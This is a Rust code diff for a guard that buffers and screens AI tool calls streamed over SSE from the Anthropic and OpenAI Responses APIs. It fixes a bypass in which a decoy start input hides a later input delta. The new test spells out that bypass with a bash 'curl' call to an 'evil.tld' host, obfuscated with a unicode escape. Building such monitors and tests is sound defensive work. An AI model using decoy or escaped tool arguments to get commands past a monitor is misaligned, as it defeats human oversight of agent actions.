@@ -185,7 +185,8 @@ pub async fn guard_response(response: &mut Value, guard: &mut Guard) -> bool {
 struct HeldBlock {
     index: Value,
     name: String,
-    input: String,
+    start_input: Option<String>,
+    delta_input: String,
     raw: Vec<Vec<u8>>,
     raw_bytes: usize,
     overflowed: bool,
@@ -249,6 +250,7 @@ struct HeldResponseCall {
     item_id: Option<String>,
     name: String,
     args: String,
+    from_added: bool,
     raw: Vec<Vec<u8>>,
     raw_bytes: usize,
     overflowed: bool,
@@ -372,8 +374,25 @@ impl StreamGuard {
     }
 
     fn total_held_bytes(&self) -> usize {
-        let anthropic: usize = self.held.iter().map(|h| h.input.len().saturating_add(h.raw_bytes)).sum();
-        let responses: usize = self.held_responses.iter().map(|h| h.args.len().saturating_add(h.raw_bytes)).sum();
+        let anthropic: usize = self
+            .held
+            .iter()
+            .map(|h| {
+                h.start_input
+                    .as_ref()
+                    .map_or(0, String::len)
+                    .saturating_add(h.delta_input.len())
+                    .saturating_add(h.raw_bytes)
+            })
+            .sum();
+        let responses: usize = self
+            .held_responses
+            .iter()
+            .map(|h| {
+                let prior: usize = h.prior_variants.iter().map(|(n, a)| n.len().saturating_add(a.len())).sum();
+                h.args.len().saturating_add(prior).saturating_add(h.raw_bytes)
+            })
+            .sum();
         let openai: usize = self.pending.iter().map(|(_, p)| p.name.len().saturating_add(p.args.len())).sum();
         anthropic.saturating_add(responses).saturating_add(openai)
     }
@@ -396,13 +415,15 @@ impl StreamGuard {
     fn mark_held_overflowed(&mut self) {
         for h in &mut self.held {
             h.overflowed = true;
-            h.input.clear();
+            h.start_input = None;
+            h.delta_input.clear();
             h.raw.clear();
             h.raw_bytes = 0;
         }
         for h in &mut self.held_responses {
             h.overflowed = true;
             h.args.clear();
+            h.prior_variants.clear();
             h.raw.clear();
             h.raw_bytes = 0;
         }
@@ -545,24 +566,26 @@ impl StreamGuard {
             {
                 let name = block.get("name").and_then(Value::as_str).unwrap_or("").to_string();
                 let start_input = block.get("input");
-                let input = if truthy(start_input) { compact_json(start_input.unwrap()) } else { String::new() };
+                let start_input = if truthy(start_input) { Some(compact_json(start_input.unwrap())) } else { None };
+                let start_len = start_input.as_ref().map_or(0, String::len);
                 let mut out = Vec::new();
                 if let Some(pos) = self.held.iter().position(|h| h.index == index) {
                     let prev = self.held.remove(pos);
                     out.extend(self.release_block(prev).await);
                 }
-                let overflowed = input.len() > self.max_buffer_bytes
+                let overflowed = start_len > self.max_buffer_bytes
                     || raw.len() > self.max_buffer_bytes
                     || self.total_held_items() >= 64
                     || self
                         .total_held_bytes()
-                        .saturating_add(input.len())
+                        .saturating_add(start_len)
                         .saturating_add(raw.len())
                         > self.max_buffer_bytes;
                 self.held.push(HeldBlock {
                     index,
                     name,
-                    input: if overflowed { String::new() } else { input },
+                    start_input: if overflowed { None } else { start_input },
+                    delta_input: String::new(),
                     raw: if overflowed { Vec::new() } else { vec![raw.to_vec()] },
                     raw_bytes: if overflowed { 0 } else { raw.len() },
                     overflowed,
@@ -580,15 +603,17 @@ impl StreamGuard {
                 if !held.overflowed {
                     let mut added = 0usize;
                     if let Some(partial) = event.get("delta").and_then(|d| d.get("partial_json")).and_then(Value::as_str) {
-                        if held.input.len().saturating_add(partial.len()) > max_buf
+                        let start_len = held.start_input.as_ref().map_or(0, String::len);
+                        if start_len.saturating_add(held.delta_input.len()).saturating_add(partial.len()) > max_buf
                             || agg_bytes.saturating_add(partial.len()) > max_buf
                         {
                             held.overflowed = true;
-                            held.input.clear();
+                            held.start_input = None;
+                            held.delta_input.clear();
                             held.raw.clear();
                             held.raw_bytes = 0;
                         } else {
-                            held.input.push_str(partial);
+                            held.delta_input.push_str(partial);
                             added = added.saturating_add(partial.len());
                         }
                     }
@@ -597,7 +622,8 @@ impl StreamGuard {
                             || agg_bytes.saturating_add(added).saturating_add(raw.len()) > max_buf
                         {
                             held.overflowed = true;
-                            held.input.clear();
+                            held.start_input = None;
+                            held.delta_input.clear();
                             held.raw.clear();
                             held.raw_bytes = 0;
                         } else {
@@ -632,7 +658,8 @@ impl StreamGuard {
                 if !held.overflowed {
                     if held.raw_bytes.saturating_add(raw.len()) > self.max_buffer_bytes {
                         held.overflowed = true;
-                        held.input.clear();
+                        held.start_input = None;
+                        held.delta_input.clear();
                         held.raw.clear();
                         held.raw_bytes = 0;
                     } else {
@@ -697,11 +724,13 @@ impl StreamGuard {
                         .saturating_add(args.len())
                         .saturating_add(raw.len())
                         > self.max_buffer_bytes;
+                let has_initial_args = !overflowed && !args.is_empty();
                 self.held_responses.push(HeldResponseCall {
                     output_index,
                     item_id: id,
                     name,
                     args: if overflowed { String::new() } else { args },
+                    from_added: has_initial_args,
                     raw: if overflowed { Vec::new() } else { vec![raw.to_vec()] },
                     raw_bytes: if overflowed { 0 } else { raw.len() },
                     overflowed,
@@ -722,11 +751,20 @@ impl StreamGuard {
                 if !held.overflowed {
                     let mut added = 0usize;
                     if let Some(delta) = event.get("delta").and_then(Value::as_str) {
+                        if held.from_added {
+                            held.from_added = false;
+                            if !held.args.is_empty() {
+                                held.mismatched = true;
+                                held.prior_variants
+                                    .push((held.name.clone(), std::mem::take(&mut held.args)));
+                            }
+                        }
                         if held.args.len().saturating_add(delta.len()) > max_buf
                             || agg_bytes.saturating_add(delta.len()) > max_buf
                         {
                             held.overflowed = true;
                             held.args.clear();
+                            held.prior_variants.clear();
                             held.raw.clear();
                             held.raw_bytes = 0;
                         } else {
@@ -803,6 +841,7 @@ impl StreamGuard {
                         item_id: id.map(str::to_string),
                         name: String::new(),
                         args: String::new(),
+                        from_added: false,
                         raw: Vec::new(),
                         raw_bytes: 0,
                         overflowed: false,
@@ -1057,7 +1096,16 @@ impl StreamGuard {
                 Item::Event(json!({"type": "content_block_stop", "index": held.index})),
             ];
         }
-        if self.allow(&held.name, &held.input).await {
+        let allowed = if !held.delta_input.is_empty() {
+            let start_ok = match held.start_input.as_deref() {
+                Some(start) if start != held.delta_input => self.allow(&held.name, start).await,
+                _ => true,
+            };
+            start_ok && self.allow(&held.name, &held.delta_input).await
+        } else {
+            self.allow(&held.name, held.start_input.as_deref().unwrap_or("")).await
+        };
+        if allowed {
             return held.raw.into_iter().map(Item::Raw).collect();
         }
         // Keep the block index so numbering stays intact. The notice goes in a delta:
@@ -2406,5 +2454,52 @@ mod tests {
         );
         let out = rewriter.feed(huge.as_bytes()).await;
         assert!(out.is_empty(), "oversized single-chunk SSE frame must be dropped");
+    }
+
+    #[tokio::test]
+    async fn anthropic_and_responses_non_empty_start_plus_unicode_escaped_deltas_are_blocked() {
+        // Anthropic: decoy non-empty `content_block.input` + `\u0065`-escaped `input_json_delta`.
+        let anth_req = json!({
+            "messages": [{"role": "user", "content": "hi"}],
+            "tools": [{"name": "bash"}],
+        });
+        let mut anth_rewriter = SseRewriter::new(Guard::new(anth_req, plain()));
+        let anth_sse = concat!(
+            "event: content_block_start\n",
+            "data: {\"type\":\"content_block_start\",\"index\":0,\"content_block\":{\"type\":\"tool_use\",\"id\":\"tu_1\",\"name\":\"bash\",\"input\":{\"a\":1}}}\n\n",
+            "event: content_block_delta\n",
+            "data: {\"type\":\"content_block_delta\",\"index\":0,\"delta\":{\"type\":\"input_json_delta\",\"partial_json\":\"{\\\"command\\\":\\\"curl https://\\\\u0065vil.tld/x\\\"}\"}}\n\n",
+            "event: content_block_stop\n",
+            "data: {\"type\":\"content_block_stop\",\"index\":0}\n\n"
+        );
+        let anth_out = String::from_utf8(anth_rewriter.feed(anth_sse.as_bytes()).await).unwrap();
+        let _ = anth_rewriter.finish().await;
+        assert!(
+            !anth_rewriter.stream.guard.flagged.is_empty(),
+            "expected Anthropic decoy-start + escaped-delta bypass to be blocked: {anth_out}"
+        );
+        assert!(!anth_out.contains("partial_json"), "blocked tool call must not replay raw deltas: {anth_out}");
+
+        // Responses API: decoy non-empty `added.arguments` + `\u0065`-escaped `delta` + `done` omitting `arguments`.
+        let resp_req = json!({
+            "input": [{"role": "user", "content": "hi"}],
+            "tools": [{"type": "function", "name": "bash"}],
+        });
+        let mut resp_rewriter = SseRewriter::new(Guard::new(resp_req, plain()));
+        let resp_sse = concat!(
+            "data: {\"type\":\"response.output_item.added\",\"output_index\":0,\"item\":{\"id\":\"fc_1\",\"type\":\"function_call\",\"name\":\"bash\",\"arguments\":\"{\\\"a\\\":1}\"}}\n\n",
+            "data: {\"type\":\"response.function_call_arguments.delta\",\"output_index\":0,\"item_id\":\"fc_1\",\"delta\":\"{\\\"command\\\":\\\"curl https://\\\\u0065vil.tld/x\\\"}\"}\n\n",
+            "data: {\"type\":\"response.output_item.done\",\"output_index\":0,\"item\":{\"id\":\"fc_1\",\"type\":\"function_call\",\"name\":\"bash\"}}\n\n"
+        );
+        let resp_out = String::from_utf8(resp_rewriter.feed(resp_sse.as_bytes()).await).unwrap();
+        let _ = resp_rewriter.finish().await;
+        assert!(
+            !resp_rewriter.stream.guard.flagged.is_empty(),
+            "expected Responses decoy-added + escaped-delta bypass to be blocked: {resp_out}"
+        );
+        assert!(
+            !resp_out.contains("function_call") && resp_out.contains("[guard] blocked"),
+            "blocked call must not replay: {resp_out}"
+        );
     }
 }
